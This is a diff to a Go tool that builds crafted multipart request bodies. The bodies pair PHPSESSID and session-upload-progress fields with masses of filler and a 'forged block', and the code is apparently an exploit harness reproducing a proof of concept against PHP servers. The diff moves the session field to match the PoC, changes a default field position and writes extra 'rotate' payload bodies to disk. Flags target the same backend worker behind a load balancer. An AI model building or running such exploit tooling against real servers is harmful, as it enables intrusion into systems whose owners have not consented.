@@ -179,10 +179,10 @@ func buildA(c config) string {
 	}
 	head := append([]part{}, parts[:k]...)
 	tail := append([]part{}, parts[k:]...)
-	parts = append(head, prog)
+	sess := part{name: "PHPSESSID", data: []byte(c.asid)}
+	parts = append(head, sess, prog)
 	parts = append(parts, tail...)
 	parts = append(parts,
-		part{name: "PHPSESSID", data: []byte(c.asid)},
 		part{name: "f", filename: "a.txt", data: []byte(strings.Repeat("A", c.afile))},
 		part{name: "big", data: []byte(strings.Repeat("B", c.hugeMB*1024*1024))},
 	)
@@ -581,7 +581,7 @@ func main() {
 	flag.IntVar(&c.sidPos, "sidpos", 0, "B: place the PHPSESSID field before filler k (0 = first, as the PoC does)")
 	flag.IntVar(&c.namePad, "namepad", 0, "B: append this many padding characters to every filler field name")
 	flag.BoolVar(&c.forgeName, "forgename", false, "B: also carry the forged block in a trailing field name")
-	flag.IntVar(&c.aProgPos, "aprogpos", 1<<30, "A: insert the session-progress field before filler k (default = after all fillers, as the PoC does)")
+	flag.IntVar(&c.aProgPos, "aprogpos", 1003, "A: insert the session-progress field before filler k (1003 = after PHPSESSID, as the PoC does; 0 = first)")
 	emit := flag.String("emit", "", "write the A and B bodies to <prefix>.A and <prefix>.B and exit")
 	ka := flag.Bool("ka", false, "send A and B on one connection (same worker behind round-robin)")
 	flag.Parse()
@@ -590,6 +590,8 @@ func main() {
 	if *emit != "" {
 		_ = os.WriteFile(*emit+".A", []byte(buildA(c)), 0o644)
 		_ = os.WriteFile(*emit+".B", []byte(buildB(c)), 0o644)
+		_ = os.WriteFile(*emit+".rotA", []byte(buildRotate(c)), 0o644)
+		_ = os.WriteFile(*emit+".rotB", []byte(buildRotateB(c)), 0o644)
 		return
 	}
 
